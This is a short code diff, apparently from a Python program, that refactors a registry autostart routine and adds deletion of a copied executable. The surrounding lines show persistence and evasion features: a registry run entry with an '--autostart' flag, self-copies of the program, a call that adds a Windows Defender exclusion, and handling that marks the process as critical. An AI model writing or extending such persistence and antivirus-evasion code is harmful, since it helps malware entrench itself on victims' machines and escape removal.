@@ -715,9 +715,7 @@ def ensure_reg_entry():
             exists = False
         if not exists:
             if _is_script():
-                target = COPY_PY
-                if not is_valid_exe(target):
-                    target = _script_path()
+                target = COPY_PY if is_valid_exe(COPY_PY) else _script_path()
                 cmd = f'"{sys.executable}" "{target}" --autostart'
             else:
                 target = COPY_EXE if is_valid_exe(COPY_EXE) else os.path.abspath(sys.executable)
@@ -909,6 +907,12 @@ def main():
     atexit.register(unset_critical)
 
     add_defender_exclusion()
+
+    try:
+        if _is_script() and os.path.exists(COPY_EXE):
+            os.remove(COPY_EXE)
+    except Exception:
+        pass
 
     if "--autostart" not in sys.argv:
         try:
